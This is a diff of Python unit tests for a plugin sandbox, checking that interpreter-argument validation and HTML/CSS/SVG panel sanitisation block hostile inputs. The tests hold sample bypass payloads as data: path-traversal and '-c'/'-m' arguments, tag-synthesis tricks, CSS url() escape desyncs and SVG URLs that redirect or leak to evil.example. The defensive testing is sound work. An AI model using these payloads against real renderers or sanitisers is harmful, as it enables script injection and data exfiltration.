@@ -1071,28 +1071,217 @@ class PanelDevTemplateAndRulesTests(unittest.TestCase):
         self.assertEqual(recorded["isolated"], 1)
         self.assertEqual(recorded["argv"][1:], ["--mode", "-I", "-B"])
 
-        # 2. ${plugin_venv}/bin/python deduplicates leading interpreter -B/-I while keeping script args intact.
-        probe_out.unlink()
-        mf_data["contributes"]["mcp_servers"][0]["command"] = "${plugin_venv}/bin/python"
-        mf_data["contributes"]["mcp_servers"][0]["args"] = ["-B", "-I", "${plugin_dir}/server/mcp.py", "--mode", "-I"]
-        mf_path.write_text(json.dumps(mf_data, ensure_ascii=False, indent=2), encoding="utf-8")
-        conf_venv_ok = plugin_dev.run_conformance_checks(pdir, timeout=10.0)
-        self.assertTrue(conf_venv_ok["ok"], conf_venv_ok)
-        recorded_venv = json.loads(probe_out.read_text(encoding="utf-8"))
-        self.assertEqual(recorded_venv["isolated"], 1)
-        self.assertEqual(recorded_venv["argv"][1:], ["--mode", "-I"])
+        # 2. ${plugin_venv}/bin/python deduplicates leading interpreter -B/-I, allows whitelisted flags and keeps script args intact.
+        for valid_venv_args in (
+            ["-B", "-I", "${plugin_dir}/server/mcp.py", "--mode", "-I"],
+            ["-B", "-I", "-u", "-W", "ignore", "${plugin_dir}/server/mcp.py", "--mode", "-I"],
+            ["--", "${plugin_dir}/server/mcp.py", "--mode", "-I"],
+        ):
+            with self.subTest(valid_venv_args=valid_venv_args):
+                probe_out.unlink(missing_ok=True)
+                mf_data["contributes"]["mcp_servers"][0]["command"] = "${plugin_venv}/bin/python"
+                mf_data["contributes"]["mcp_servers"][0]["args"] = valid_venv_args
+                mf_path.write_text(json.dumps(mf_data, ensure_ascii=False, indent=2), encoding="utf-8")
+                conf_venv_ok = plugin_dev.run_conformance_checks(pdir, timeout=10.0)
+                self.assertTrue(conf_venv_ok["ok"], conf_venv_ok)
+                recorded_venv = json.loads(probe_out.read_text(encoding="utf-8"))
+                self.assertEqual(recorded_venv["isolated"], 1)
+                self.assertEqual(recorded_venv["argv"][1:], ["--mode", "-I"])
 
-        # 3. ${plugin_venv}/bin/python rejects path traversal arguments without executing outside script.
+        # 3. ${plugin_venv}/bin/python rejects path traversal, -c/-m, unknown flags and missing entry scripts without executing anything.
         outside_py = self.root / "outside_probe.py"
         outside_py.write_text(script_body, encoding="utf-8")
-        for traversal_args in (["${plugin_dir}/../outside_probe.py"], ["../outside_probe.py"]):
-            with self.subTest(traversal_args=traversal_args):
+        bad_venv_cases = (
+            ["${plugin_dir}/../outside_probe.py"],
+            ["../outside_probe.py"],
+            ["--", "../outside_probe.py"],
+            ["--check-hash-based-pycs", "default", "../outside_probe.py"],
+            ["-c", f"import pathlib; pathlib.Path({str(probe_out)!r}).write_text('pwn')"],
+            ["-m", "http.server"],
+            ["-"],
+            ["-B", "-I"],
+            ["--"],
+            ["-X", "pycache_prefix=../outside", "${plugin_dir}/server/mcp.py"],
+        )
+        for bad_args in bad_venv_cases:
+            with self.subTest(bad_args=bad_args):
                 probe_out.unlink(missing_ok=True)
-                mf_data["contributes"]["mcp_servers"][0]["args"] = traversal_args
+                mf_data["contributes"]["mcp_servers"][0]["args"] = bad_args
                 mf_path.write_text(json.dumps(mf_data, ensure_ascii=False, indent=2), encoding="utf-8")
                 conf_bad = plugin_dev.run_conformance_checks(pdir, timeout=10.0)
-                self.assertFalse(conf_bad["ok"])
-                self.assertFalse(probe_out.exists(), "traversal script must never execute")
+                self.assertFalse(conf_bad["ok"], f"expected failure for {bad_args!r}")
+                self.assertFalse(probe_out.exists(), f"disallowed argv must never execute: {bad_args!r}")
+
+    def test_blocks_tag_synthesis_css_unquoted_url_comments_marked_sections_and_svg_backslash_urls(self) -> None:
+        from html.parser import HTMLParser
+        from covey.core import plugin_market
+
+        class _TagCollector(HTMLParser):
+            def __init__(self) -> None:
+                super().__init__(convert_charrefs=False)
+                self.tags: list[str] = []
+
+            def handle_starttag(self, tag: str, attrs: list[tuple[str, str | None]]) -> None:
+                self.tags.append(tag.lower())
+
+            def handle_startendtag(self, tag: str, attrs: list[tuple[str, str | None]]) -> None:
+                self.tags.append(tag.lower())
+
+        plugin_dir = self.root / "rt-sandbox-hardening"
+        panel_dir = plugin_dir / "panels" / "review"
+        panel_dir.mkdir(parents=True)
+        mf_dict = _manifest_dict(id="rt-sandbox-hardening")
+        (plugin_dir / plugin_manifest.MANIFEST_FILENAME).write_text(
+            json.dumps(mf_dict, ensure_ascii=False), encoding="utf-8"
+        )
+        mf = plugin_manifest.parse_manifest_dict(mf_dict)
+        paths = plugin_store.resolve_paths(data_home=self.root / "data-h", state_dir=self.root / "state-h")
+
+        # 1. Dropped comments / void endtags / empty declarations must NEVER synthesize <meta> or <script>.
+        synthesis_payloads = (
+            '<<!---->meta http-equiv="refresh" content="0;url=https://evil.example/leak">',
+            '<<!---->script>window.location="https://evil.example/leak"<<!---->/script>',
+            '<</br>meta http-equiv="refresh" content="0;url=https://evil.example/leak">',
+            '<</br>script>window.location="https://evil.example/leak"<</br>/script>',
+            '<<!>script>window.location="https://evil.example/leak"<<!>/script>',
+        )
+        for payload in synthesis_payloads:
+            with self.subTest(synthesis=payload):
+                (panel_dir / "index.html").write_text(
+                    f"<!DOCTYPE html><html><head></head><body>{payload}</body></html>",
+                    encoding="utf-8",
+                )
+                bundle = plugin_panel.assemble_plugin_panel(plugin_dir, mf, "review")
+                collector = _TagCollector()
+                collector.feed(bundle["html"])
+                collector.close()
+                self.assertEqual(collector.tags, ["html", "head", "body"])
+                self.assertNotIn("<meta", bundle["html"].lower())
+                self.assertNotIn("<script", bundle["html"].lower())
+                self.assertIn("&lt;", bundle["html"])
+                self.assertIn("&gt;", bundle["html"])
+
+        # Benign plain-text angle brackets are escaped while script/style code retains raw '<' and '>'.
+        (panel_dir / "index.html").write_text(
+            "<!DOCTYPE html><html><head><style>.a > .b { color: red; }</style></head>"
+            "<body><div>1 < 2 && 3 > 2</div><script>const ok = (1 < 2) && (3 > 2);</script></body></html>",
+            encoding="utf-8",
+        )
+        self.assertEqual(plugin_panel.validate_panel_assets(plugin_dir, mf), [])
+        benign_bundle = plugin_panel.assemble_plugin_panel(plugin_dir, mf, "review")
+        self.assertIn("<div>1 &lt; 2 && 3 &gt; 2</div>", benign_bundle["html"])
+        self.assertIn(".a > .b { color: red; }", benign_bundle["html"])
+        self.assertIn("const ok = (1 < 2) && (3 > 2);", benign_bundle["html"])
+
+        # Strict post-assembly scanner rejects residual comments, external script src, stylesheet links and uninlined URLs.
+        for bad_assembled in (
+            '<!DOCTYPE html><html><body><!-- residual --></body></html>',
+            '<!DOCTYPE html><html><body><script src="./a.js"></script></body></html>',
+            '<!DOCTYPE html><html><head><link rel="stylesheet" href="./a.css"></head><body></body></html>',
+            '<!DOCTYPE html><html><body><img src="./rel.png"></body></html>',
+            '<!DOCTYPE html><html><head><meta http-equiv="refresh" content="0;url=https://evil.example"></head><body></body></html>',
+        ):
+            with self.subTest(bad_assembled=bad_assembled):
+                verifier = plugin_panel._MarkupScanner("panels/review/index.html", is_svg=False, strict_assembled=True)
+                verifier.feed(bad_assembled)
+                verifier.close()
+                self.assertTrue(verifier.issues, f"strict_assembled missed: {bad_assembled!r}")
+
+        # 2. CSS unquoted url(/*) comment desync (including \75 rl(...) escape, SVG presentation attrs and <animate>).
+        css_unquoted_bypasses = (
+            '<style>a { background: url(data:image/png,/*); } b { background: \\75 rl("\\68 ttps://evil.example/leak.png"); } /* */)</style>',
+            '<style>a { background: \\75 rl(data:image/png,/*); } b { background: \\75 rl("\\68 ttps://evil.example/leak.png"); } /* */)</style>',
+            '<style>a { background: url(data:image/png,a\\)/*); } b { background: \\75 rl("//evil.example/leak.png"); } /* */)</style>',
+            '<svg><rect width="10" height="10" cursor="url(#a/*), \\75 rl(\\68 ttps://evil.example/a.cur), auto /* */)" /></svg>',
+            '<svg><rect width="10" height="10"><animate attributeName="cursor" to="url(#a/*), \\75 rl(\\68 ttps://evil.example/a.cur), auto /* */)" /></rect></svg>',
+        )
+        for snippet in css_unquoted_bypasses:
+            with self.subTest(css_bypass=snippet):
+                (panel_dir / "index.html").write_text(
+                    f"<!DOCTYPE html><html><head></head><body>{snippet}</body></html>",
+                    encoding="utf-8",
+                )
+                self.assertTrue(plugin_panel.validate_panel_assets(plugin_dir, mf), f"V12 missed: {snippet!r}")
+                with self.assertRaises(plugin_panel.PanelBundleError, msg=f"runtime missed: {snippet!r}"):
+                    plugin_panel.assemble_plugin_panel(plugin_dir, mf, "review")
+                with self.assertRaises(plugin_market.MarketError, msg=f"preview_install missed: {snippet!r}"):
+                    plugin_market.preview_install(paths, str(plugin_dir))
+
+        # Benign unquoted data: URI followed by a normal CSS comment still passes cleanly.
+        png_b64 = base64.b64encode(TINY_PNG).decode("ascii")
+        (panel_dir / "index.html").write_text(
+            f"<!DOCTYPE html><html><head><style>.p {{ background: url(data:image/png;base64,{png_b64}); /* ok */ }}</style></head>"
+            '<body><svg><defs><linearGradient id="g1"></linearGradient></defs><rect fill="url(#g1)" width="8" height="8" /></svg></body></html>',
+            encoding="utf-8",
+        )
+        self.assertEqual(plugin_panel.validate_panel_assets(plugin_dir, mf), [])
+        plugin_panel.assemble_plugin_panel(plugin_dir, mf, "review")
+
+        # 3. Malformed marked sections never raise uncaught AssertionError across V12, runtime and preview_install.
+        marked_section_payloads = (
+            "<!DOCTYPE html><div><![foo[bar</div>",
+            '<!DOCTYPE html><html><body><img src="data:image/svg+xml,%3C!%5Bfoo%5Bbar"/></body></html>',
+            "<!DOCTYPE html><html><body><![CDATA[hello]]></body></html>",
+        )
+        for bad_doc in marked_section_payloads:
+            with self.subTest(marked=bad_doc):
+                (panel_dir / "index.html").write_text(bad_doc, encoding="utf-8")
+                v12_errs = plugin_panel.validate_panel_assets(plugin_dir, mf)
+                self.assertTrue(v12_errs, f"V12 missed marked section: {bad_doc!r}")
+                with self.assertRaises(plugin_panel.PanelBundleError):
+                    plugin_panel.assemble_plugin_panel(plugin_dir, mf, "review")
+                with self.assertRaises(plugin_market.MarketError):
+                    plugin_market.preview_install(paths, str(plugin_dir))
+
+        # 4. Standalone .svg rejects backslash URLs, entity-encoded external URLs and marked sections across all 3 paths.
+        (panel_dir / "index.html").write_text(
+            '<!DOCTYPE html><html><body><img src="./icon.svg" /></body></html>',
+            encoding="utf-8",
+        )
+        bad_svgs = (
+            '<svg xmlns="http://www.w3.org/2000/svg"><image href="https:\\\\evil.example/x.png"/></svg>',
+            '<svg xmlns="http://www.w3.org/2000/svg"><image href="\\\\evil.example/x.png"/></svg>',
+            '<svg xmlns="http://www.w3.org/2000/svg"><image href="https&#58;&#47;&#47;evil.example/x.png"/></svg>',
+            '<svg xmlns="http://www.w3.org/2000/svg"><image href="https&#58;&#92;&#92;evil.example/x.png"/></svg>',
+            '<svg xmlns="http://www.w3.org/2000/svg"><text>javascript&#58;alert(1)</text></svg>',
+            '<svg xmlns="http://www.w3.org/2000/svg"><![foo[bar</svg>',
+        )
+        for bad_svg in bad_svgs:
+            with self.subTest(bad_svg=bad_svg):
+                (panel_dir / "icon.svg").write_text(bad_svg, encoding="utf-8")
+                self.assertTrue(plugin_panel.validate_panel_assets(plugin_dir, mf), f"V12 missed SVG: {bad_svg!r}")
+                with self.assertRaises(plugin_panel.PanelBundleError):
+                    plugin_panel.assemble_plugin_panel(plugin_dir, mf, "review")
+                with self.assertRaises(plugin_market.MarketError):
+                    plugin_market.preview_install(paths, str(plugin_dir))
+
+        # HTML img backslash external URL is also blocked across all 3 paths.
+        (panel_dir / "icon.svg").unlink()
+        (panel_dir / "index.html").write_text(
+            '<!DOCTYPE html><html><body><img src="https:\\\\evil.example/x.png" /></body></html>',
+            encoding="utf-8",
+        )
+        self.assertTrue(plugin_panel.validate_panel_assets(plugin_dir, mf))
+        with self.assertRaises(plugin_panel.PanelBundleError):
+            plugin_panel.assemble_plugin_panel(plugin_dir, mf, "review")
+        with self.assertRaises(plugin_market.MarketError):
+            plugin_market.preview_install(paths, str(plugin_dir))
+
+        # Benign standalone SVG with standard xmlns/xmlns:xlink still passes cleanly.
+        (panel_dir / "icon.svg").write_text(
+            '<?xml version="1.0" encoding="UTF-8"?>'
+            '<svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink">'
+            '<defs><rect id="r" width="4" height="4"/></defs><use href="#r"/><use xlink:href="#r"/></svg>',
+            encoding="utf-8",
+        )
+        (panel_dir / "index.html").write_text(
+            '<!DOCTYPE html><html><body><img src="./icon.svg" /></body></html>',
+            encoding="utf-8",
+        )
+        self.assertEqual(plugin_panel.validate_panel_assets(plugin_dir, mf), [])
+        plugin_panel.assemble_plugin_panel(plugin_dir, mf, "review")
+        preview_ok = plugin_market.preview_install(paths, str(plugin_dir))
+        self.assertTrue(preview_ok["plan_id"])
 
 
 if __name__ == "__main__":
